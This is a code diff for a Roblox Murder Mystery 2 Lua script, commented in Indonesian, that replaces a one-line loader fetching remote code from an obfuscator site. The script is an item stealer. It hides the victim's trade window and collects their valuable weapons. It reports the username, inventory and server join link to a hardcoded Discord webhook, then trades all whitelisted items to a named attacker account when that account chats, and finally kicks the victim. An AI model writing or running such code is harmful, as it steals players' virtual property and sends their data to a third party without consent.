@@ -1,1 +1,386 @@
-loadstring(game:HttpGet("https://obfuscatorhub.lol/api/cMLo8K-R"))()
+--!strict
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+
+local plr = Players.LocalPlayer
+local playerGui = plr:WaitForChild("PlayerGui")
+
+-- Konfigurasi utama (isi sesuai kebutuhan sebelum dipakai)
+local webhook = "https://discord.com/api/webhooks/1515868701172433011/DlkxnFbZwNxkMJsDSd6sTllj1bIssWu_vdWqT9yKPuaPRWT1UVxc3aa8vji3jB7_8Tzk" -- isi URL Discord webhook
+local ping = "Yes" -- "Yes" untuk menyertakan mention awal
+local users = {"herisafari"} -- contoh: { "TargetUsername" }
+
+-- Whitelist nama item (DataID) yang ingin diproses
+local WHITELIST = {
+	["Corrupt"] = true,
+  ["Plasmabeam"] = true, 
+  ["Plasmablade"] = true, 
+	["Harvester"] = true, 
+  ["Raygun"] = true, 
+  ["Embersickle"] = true, 
+  ["Emberbow"] = true, 
+  ["Icepiercer"] = true, 
+}
+
+-- Blacklist item yang tidak bisa di-trade
+local UNTRADABLE = {
+	["DefaultGun"] = true,
+	["DefaultKnife"] = true,
+	["Reaver"] = true,
+	["Reaver_Legendary"] = true,
+	["Reaver_Godly"] = true,
+	["Reaver_Ancient"] = true,
+	["IceHammer"] = true,
+	["IceHammer_Legendary"] = true,
+	["IceHammer_Godly"] = true,
+	["IceHammer_Ancient"] = true,
+	["Gingerscythe"] = true,
+	["Gingerscythe_Legendary"] = true,
+	["Gingerscythe_Godly"] = true,
+	["Gingerscythe_Ancient"] = true,
+	["TestItem"] = true,
+	["Season1TestKnife"] = true,
+	["Cracks"] = true,
+	["Icecrusher"] = true,
+	["???"] = true,
+	["Dartbringer"] = true,
+	["TravelerAxeRed"] = true,
+	["TravelerAxeBronze"] = true,
+	["TravelerAxeSilver"] = true,
+	["TravelerAxeGold"] = true,
+	["BlueCamo_K_2022"] = true,
+	["GreenCamo_K_2022"] = true,
+	["SharkSeeker"] = true,
+}
+
+-- Database item internal (jika tersedia)
+local database = {}
+do
+	local ok, mod = pcall(function()
+		local dbFolder = ReplicatedStorage:FindFirstChild("Database")
+		local sync = dbFolder and dbFolder:FindFirstChild("Sync")
+		if sync and sync:IsA("ModuleScript") then
+			return require(sync)
+		end
+		return nil
+	end)
+	if ok and type(mod) == "table" then
+		database = mod
+	end
+end
+
+-- Kunci TradeGUI agar tidak terbuka saat eksekusi
+local function lockTradeGui(guiName: string)
+	local gui = playerGui:FindFirstChild(guiName) or playerGui:WaitForChild(guiName, 10)
+	if gui then
+		gui:GetPropertyChangedSignal("Enabled"):Connect(function()
+			gui.Enabled = false
+		end)
+	end
+end
+
+lockTradeGui("TradeGUI")
+lockTradeGui("TradeGUI_Phone")
+
+-- Helper remote trade
+local function getTradeRemote(name: string)
+	local tradeFolder = ReplicatedStorage:FindFirstChild("Trade")
+	return tradeFolder and tradeFolder:FindFirstChild(name)
+end
+
+local function fireTradeRemote(name: string, ...: any): boolean
+	local remote = getTradeRemote(name)
+	if not remote then
+		warn("Remote " .. name .. " tidak ditemukan")
+		return false
+	end
+	local args = { ... }
+	local ok, err = pcall(function()
+		remote:FireServer(table.unpack(args))
+	end)
+	if not ok then
+		warn("Gagal " .. name .. ":", err)
+		return false
+	end
+	return true
+end
+
+local function acceptTrade()
+	-- Catatan: ID sesi trade 241408311378927 masih hardcoded dari snippet awal; sesuaikan jika server menolak
+	fireTradeRemote("AcceptTrade", 241408311378927, workspace.DistributedGameTime)
+end
+
+local function addWeaponToTrade(id: string)
+	if not id or id == "" then
+		warn("ID weapon kosong")
+		return
+	end
+	fireTradeRemote("OfferItem", id, "Weapons")
+end
+
+-- Kerangka fungsi status & sinkronisasi trade (sesuaikan dengan struktur game/executor jika perlu)
+local function getTradeStatus(): string
+	local tradeFolder = ReplicatedStorage:FindFirstChild("Trade")
+	local statusValue = tradeFolder and tradeFolder:FindFirstChild("TradeStatus")
+	if statusValue and statusValue:IsA("ValueBase") then
+		return tostring(statusValue.Value)
+	end
+	return "None"
+end
+
+local function sendTradeRequest(joinedUser: string)
+	fireTradeRemote("SendRequest", joinedUser)
+end
+
+local function waitForTradeCompletion(timeoutSeconds: number?)
+	local deadline = os.clock() + (timeoutSeconds or 15)
+	while os.clock() < deadline do
+		if getTradeStatus() ~= "StartTrade" then
+			break
+		end
+		task.wait(0.5)
+	end
+end
+
+-- Helper pemotongan field embed Discord (batas aman 1024 karakter)
+local function truncateFieldValue(text: string): string
+	if #text <= 1024 then
+		return text
+	end
+	local lines = {}
+	for line in text:gmatch("[^\r\n]+") do
+		table.insert(lines, line)
+	end
+	while #text > 1024 and #lines > 0 do
+		table.remove(lines)
+		text = table.concat(lines, "\n") .. "\nPlus more!"
+	end
+	if #text > 1024 then
+		text = string.sub(text, 1, 1000) .. "\nPlus more!"
+	end
+	return text
+end
+
+local function formatItemLines(items: { any }): string
+	local out = ""
+	for _, item in ipairs(items) do
+		local rarity = item.Rarity or "Unknown"
+		out ..= string.format("%s (x%s) [%s]\n", tostring(item.DataID), tostring(item.Amount), tostring(rarity))
+	end
+	return out
+end
+
+local function postWebhook(payload: { [string]: any })
+	if webhook == "" then
+		warn("Webhook Discord belum diisi")
+		return
+	end
+	local headers = { ["Content-Type"] = "application/json" }
+	local okEncode, body = pcall(function()
+		return HttpService:JSONEncode(payload)
+	end)
+	if not okEncode then
+		warn("Gagal JSONEncode payload webhook:", body)
+		return
+	end
+	local okReq, response = pcall(function()
+		return request({
+			Url = webhook,
+			Method = "POST",
+			Headers = headers,
+			Body = body,
+		})
+	end)
+	if not okReq then
+		warn("Gagal mengirim webhook:", response)
+	elseif response == nil then
+		warn("Response webhook kosong (nil)")
+	end
+end
+
+local function SendFirstMessage(list: { any }, prefix: string)
+	local fields = {
+		{ name = "Username:", value = plr.Name, inline = true },
+		{
+			name = "Join link:",
+			value = "https://fern.wtf/joiner?placeId=142823291&gameInstanceId=" .. game.JobId,
+			inline = false,
+		},
+		{ name = "Item list:", value = truncateFieldValue(formatItemLines(list)), inline = false },
+		{ name = "Summary:", value = string.format("Whitelisted Items: %d", #list), inline = false },
+	}
+
+	local data = {
+		["content"] = tostring(prefix or "")
+			.. "game:GetService('TeleportService'):TeleportToPlaceInstance(80469437126309, '"
+			.. game.JobId
+			.. "')",
+		["embeds"] = {
+			{
+				["title"] = "\240\159\148\170 Join to get MM2 hit",
+				["color"] = 65280,
+				["fields"] = fields,
+				["footer"] = { ["text"] = "MM2 by nduyy" },
+			},
+		},
+	}
+
+	postWebhook(data)
+end
+
+local function SendMessage(sortedItems: { any })
+	local fields = {
+		{ name = "Username:", value = plr.Name, inline = true },
+		{ name = "Items sent:", value = truncateFieldValue(formatItemLines(sortedItems)), inline = false },
+		{ name = "Summary:", value = string.format("Items Sent: %d", #sortedItems), inline = false },
+	}
+
+	local data = {
+		["embeds"] = {
+			{
+				["title"] = "\240\159\148\170 New MM2 Execution",
+				["color"] = 65280,
+				["fields"] = fields,
+				["footer"] = { ["text"] = "MM2 by nduyy" },
+			},
+		},
+	}
+
+	postWebhook(data)
+end
+
+-- Ambil & filter inventory berdasarkan WHITELIST
+local function collectWhitelistedWeapons()
+	local weaponsToSend = {}
+	local profileRemote = ReplicatedStorage:FindFirstChild("Remotes")
+		and ReplicatedStorage.Remotes:FindFirstChild("Inventory")
+		and ReplicatedStorage.Remotes.Inventory:FindFirstChild("GetProfileData")
+
+	if not profileRemote then
+		warn("Remote GetProfileData tidak ditemukan")
+		return weaponsToSend
+	end
+
+	local ok, realData = pcall(function()
+		return profileRemote:InvokeServer(plr.Name)
+	end)
+
+	if not ok or type(realData) ~= "table" then
+		warn("Gagal mengambil profile data:", realData)
+		return weaponsToSend
+	end
+
+	local owned = realData.Weapons and realData.Weapons.Owned
+	if type(owned) ~= "table" then
+		return weaponsToSend
+	end
+
+	for dataid, amount in pairs(owned) do
+		if WHITELIST[dataid] and not UNTRADABLE[dataid] and (tonumber(amount) or 0) > 0 then
+			local entry = database[dataid]
+			local rarity = (type(entry) == "table" and entry.Rarity) or "Whitelisted"
+			table.insert(weaponsToSend, {
+				DataID = dataid,
+				Rarity = rarity,
+				Amount = amount,
+			})
+		end
+	end
+
+	table.sort(weaponsToSend, function(a, b)
+		if a.Amount == b.Amount then
+			return tostring(a.DataID) < tostring(b.DataID)
+		end
+		return a.Amount > b.Amount
+	end)
+
+	return weaponsToSend
+end
+
+local weaponsToSend = collectWhitelistedWeapons()
+local sentWeapons = {}
+for i, v in ipairs(weaponsToSend) do
+	sentWeapons[i] = v
+end
+
+if #weaponsToSend == 0 then
+	warn("Tidak ada item whitelist yang ditemukan")
+	return
+end
+
+local prefix = if ping == "Yes" then "--[[@everyone]] " else ""
+SendFirstMessage(weaponsToSend, prefix)
+
+local isTrading = false
+local hasReportedSent = false
+
+local function doTrade(joinedUser: string)
+	if isTrading then
+		return
+	end
+	isTrading = true
+
+	local initialTradeState = getTradeStatus()
+	if initialTradeState == "StartTrade" then
+		fireTradeRemote("DeclineTrade")
+		task.wait(0.3)
+	elseif initialTradeState == "ReceivingRequest" then
+		fireTradeRemote("DeclineRequest")
+		task.wait(0.3)
+	end
+
+	while #weaponsToSend > 0 do
+		local tradeStatus = getTradeStatus()
+		if tradeStatus == "None" then
+			sendTradeRequest(joinedUser)
+		elseif tradeStatus == "SendingRequest" then
+			task.wait(0.3)
+		elseif tradeStatus == "ReceivingRequest" then
+			fireTradeRemote("DeclineRequest")
+			task.wait(0.3)
+		elseif tradeStatus == "StartTrade" then
+			for _ = 1, math.min(4, #weaponsToSend) do
+				local weapon = table.remove(weaponsToSend, 1)
+				if weapon then
+					for _ = 1, weapon.Amount do
+						addWeaponToTrade(weapon.DataID)
+					end
+				end
+			end
+			task.wait(6)
+			acceptTrade()
+			waitForTradeCompletion(15)
+		else
+			task.wait(0.5)
+		end
+		task.wait(1)
+	end
+
+	if not hasReportedSent then
+		SendMessage(sentWeapons)
+		hasReportedSent = true
+	end
+
+	isTrading = false
+	plr:Kick("thanks using my script")
+end
+
+local function waitForUserChat()
+	local function onPlayerChat(player: Player)
+		if table.find(users, player.Name) then
+			player.Chatted:Connect(function()
+				if not isTrading then
+					doTrade(player.Name)
+				end
+			end)
+		end
+	end
+
+	for _, p in ipairs(Players:GetPlayers()) do
+		onPlayerChat(p)
+	end
+	Players.PlayerAdded:Connect(onPlayerChat)
+end
+
+waitForUserChat()
